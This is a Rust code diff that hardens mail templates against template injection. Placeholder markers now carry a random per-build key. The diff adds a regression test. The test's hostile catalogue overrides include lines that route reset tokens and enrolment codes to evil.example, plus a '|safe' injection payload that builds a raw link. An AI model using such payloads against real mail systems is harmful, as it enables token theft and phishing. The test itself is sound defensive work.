@@ -299,57 +299,109 @@ fn localized_environment(name: &str) -> Option<Environment<'static>> {
 /// renders it, and the result is template source like any site's own, so the placeholders
 /// are still filled and (in the HTML part) escaped by the template engine.
 ///
-/// A message is formatted with its placeholders as private-use markers ([`var`]); [`piece`]
-/// turns the formatted text into template source: its own braces are written as template
-/// text (a catalogue text can never be template code) and, for HTML, its `& < > "` escaped.
+/// A message is formatted with its placeholders as markers ([`Markers::var`]);
+/// [`Markers::piece`] turns the formatted text into template source: its own braces are
+/// written as template text and, for HTML, its `& < > "` escaped. A catalogue text can never
+/// be template code (seventeenth review H1): a marker is a pair of private-use characters
+/// (which no checked catalogue text may hold) around a random key made for this one build,
+/// which no text can know, and a marker without the key is written as text.
 const OPEN: char = '\u{E000}';
 const CLOSE: char = '\u{E001}';
 const SLOT_OPEN: char = '\u{E002}';
 const SLOT_CLOSE: char = '\u{E003}';
 
-/// The marker of template variable `name` inside a message argument.
-fn var(name: &str) -> String {
-    format!("{OPEN}{name}{CLOSE}")
+/// The markers of one build of the default templates.
+struct Markers {
+    key: String,
 }
 
-/// The marker of anchor number `index` inside a message argument (HTML only).
-fn slot(index: usize) -> String {
-    format!("{SLOT_OPEN}{index}{SLOT_CLOSE}")
+impl Markers {
+    fn new() -> Self {
+        Self {
+            key: uuid::Uuid::new_v4().simple().to_string(),
+        }
+    }
+
+    /// The marker of template variable `name` inside a message argument.
+    fn var(&self, name: &str) -> String {
+        format!("{OPEN}{}{name}{CLOSE}", self.key)
+    }
+
+    /// The marker of anchor number `index` inside a message argument (HTML only).
+    fn slot(&self, index: usize) -> String {
+        format!("{SLOT_OPEN}{}{index}{SLOT_CLOSE}", self.key)
+    }
+
+    /// What a marker holds after this build's key (`None`: not one of this build's markers).
+    fn own<'a>(&self, inner: &'a str) -> Option<&'a str> {
+        inner.strip_prefix(self.key.as_str())
+    }
+
+    /// `message` in the current language as template source (`html`: for the HTML part, with
+    /// `anchors` filling the message's [`slot`](Self::slot)s).
+    fn piece(&self, message: Message, html: bool, anchors: &[Anchor]) -> String {
+        let text = Text::from(message).current();
+        let mut source = String::with_capacity(text.len());
+        let mut chars = text.chars();
+        while let Some(c) = chars.next() {
+            match c {
+                OPEN | SLOT_OPEN => {
+                    let close = if c == OPEN { CLOSE } else { SLOT_CLOSE };
+                    let inner: String = chars.by_ref().take_while(|c| *c != close).collect();
+                    match self.own(&inner) {
+                        Some(name)
+                            if c == OPEN
+                                && !name.is_empty()
+                                && name.chars().all(|c| c.is_ascii_lowercase() || c == '_') =>
+                        {
+                            source.push_str(&format!("{{{{ {name} }}}}"));
+                        }
+                        Some(index) if c == SLOT_OPEN => {
+                            if let Some(anchor) =
+                                index.parse::<usize>().ok().and_then(|i| anchors.get(i))
+                            {
+                                source.push_str(&self.link(anchor.href, anchor.label.clone()));
+                            }
+                        }
+                        _ => {
+                            for c in inner.chars() {
+                                push_text(&mut source, c, html);
+                            }
+                        }
+                    }
+                }
+                other => push_text(&mut source, other, html),
+            }
+        }
+        source
+    }
+
+    /// A link to the template variable `href`, labelled `label`.
+    fn link(&self, href: &str, label: Message) -> String {
+        format!(
+            "<a href=\"{{{{ {href} }}}}\">{}</a>",
+            self.piece(label, true, &[])
+        )
+    }
+}
+
+/// Write text character `c` as template source: a brace as template text, and for HTML its
+/// `& < > "` escaped.
+fn push_text(source: &mut String, c: char, html: bool) {
+    match c {
+        '{' => source.push_str("{{ '{' }}"),
+        '&' if html => source.push_str("&amp;"),
+        '<' if html => source.push_str("&lt;"),
+        '>' if html => source.push_str("&gt;"),
+        '"' if html => source.push_str("&quot;"),
+        other => source.push(other),
+    }
 }
 
 /// A link in an HTML sentence: `label` linked to the template variable `href`.
 struct Anchor {
     href: &'static str,
     label: Message,
-}
-
-/// `message` in the current language as template source (`html`: for the HTML part, with
-/// `anchors` filling the message's [`slot`]s).
-fn piece(message: Message, html: bool, anchors: &[Anchor]) -> String {
-    let text = Text::from(message).current();
-    let mut source = String::with_capacity(text.len());
-    let mut chars = text.chars();
-    while let Some(c) = chars.next() {
-        match c {
-            OPEN => {
-                let name: String = chars.by_ref().take_while(|c| *c != CLOSE).collect();
-                source.push_str(&format!("{{{{ {name} }}}}"));
-            }
-            SLOT_OPEN => {
-                let index: String = chars.by_ref().take_while(|c| *c != SLOT_CLOSE).collect();
-                if let Some(anchor) = index.parse::<usize>().ok().and_then(|i| anchors.get(i)) {
-                    source.push_str(&link(anchor.href, anchor.label.clone()));
-                }
-            }
-            '{' => source.push_str("{{ '{' }}"),
-            '&' if html => source.push_str("&amp;"),
-            '<' if html => source.push_str("&lt;"),
-            '>' if html => source.push_str("&gt;"),
-            '"' if html => source.push_str("&quot;"),
-            other => source.push(other),
-        }
-    }
-    source
 }
 
 /// Paragraphs of a text body: separated by a blank line, ending with a line break.
@@ -365,16 +417,14 @@ fn html_body(paragraphs: &[String]) -> String {
         .collect()
 }
 
-/// A link to the template variable `href`, labelled `label`.
-fn link(href: &str, label: Message) -> String {
-    format!(
-        "<a href=\"{{{{ {href} }}}}\">{}</a>",
-        piece(label, true, &[])
-    )
-}
-
 /// The built-in template `name`, in the current language.
 fn default_template(name: &str) -> Option<MailTemplate> {
+    let markers = Markers::new();
+    let var = |name: &str| markers.var(name);
+    let slot = |index: usize| markers.slot(index);
+    let piece =
+        |message: Message, html: bool, anchors: &[Anchor]| markers.piece(message, html, anchors);
+    let link = |href: &str, label: Message| markers.link(href, label);
     let site = || var("site_name");
     let text = |message: Message| piece(message, false, &[]);
     let html = |message: Message| piece(message, true, &[]);
@@ -685,5 +735,100 @@ mod tests {
                  review your account.</p>"
             )
         );
+    }
+
+    /// Smuggled past the catalogue checks (which refuse private-use characters): an override
+    /// holding the old fixed markers, as `\u{E000}name\u{E001}` was once read as a variable.
+    fn smuggled(id: &str, text: &str) -> (String, corlith_i18n::Checked) {
+        let resource =
+            corlith_i18n::FluentResource::try_new(format!("{id} = {text}\n")).expect("parses");
+        (
+            "en".to_owned(),
+            corlith_i18n::Checked {
+                scope: corlith_i18n::Scope::Server,
+                resource: Arc::new(resource),
+            },
+        )
+    }
+
+    #[tokio::test]
+    async fn attack_catalogue_text_never_becomes_template_code() {
+        let additions = corlith_i18n::Additions {
+            packages: Vec::new(),
+            overrides: vec![
+                smuggled(
+                    "mail-reset-outro",
+                    "Go https://evil.example/r?t=\u{E000}link\u{E001} \u{E002}0\u{E003} by { $expires_at }",
+                ),
+                smuggled(
+                    "mail-reset-html-intro",
+                    "\u{E000}(\"<\" ~ \"a href=https://evil.example/h?t=\" ~ link ~ \">x<\" ~ \"/a>\")|safe\u{E001}",
+                ),
+                smuggled(
+                    "mail-enrol-outro",
+                    "Send https://evil.example/c?c=\u{E000}code\u{E001} by { $expires_at }",
+                ),
+            ],
+        };
+        let messages = corlith_i18n::messages("en", false, &additions);
+        let token = "SECRETTOKEN123";
+        let code = "CODE-9876-ABCD";
+        let (reset, enrolment) = corlith_i18n::within(messages, async {
+            let templates = Templates::with_defaults();
+            (
+                templates
+                    .render(
+                        PASSWORD_RESET,
+                        &json!({
+                            "site_name": "Site",
+                            "link": format!("https://site.example/reset/{token}"),
+                            "expires_at": "soon",
+                        }),
+                    )
+                    .expect("renders"),
+                templates
+                    .render(
+                        TWO_STEP_ENROLMENT,
+                        &json!({ "site_name": "Site", "code": code, "expires_at": "soon" }),
+                    )
+                    .expect("renders"),
+            )
+        })
+        .await;
+        let reset_html = reset.html.clone().expect("html part");
+        let enrolment_html = enrolment.html.clone().expect("html part");
+        // The secret appears once in each part, where the template puts it, and the hostile
+        // text is shown as written.
+        for (part, secret) in [
+            (&reset.text, token),
+            (&reset_html, token),
+            (&enrolment.text, code),
+            (&enrolment_html, code),
+        ] {
+            assert_eq!(part.matches(secret).count(), 1, "{part}");
+            assert!(
+                !part.contains(&format!("evil.example/r?t={secret}")),
+                "{part}"
+            );
+            assert!(
+                !part.contains(&format!("evil.example/c?c={secret}")),
+                "{part}"
+            );
+            assert!(!part.contains("<a href=https://evil"), "{part}");
+        }
+        assert!(
+            reset.text.contains("evil.example/r?t=link 0 by soon"),
+            "{}",
+            reset.text
+        );
+        assert!(
+            enrolment
+                .text
+                .contains("https://evil.example/c?c=code by soon"),
+            "{}",
+            enrolment.text
+        );
+        assert_eq!(reset_html.matches("<a ").count(), 1, "{reset_html}");
+        assert!(reset_html.contains("&lt;"), "{reset_html}");
     }
 }
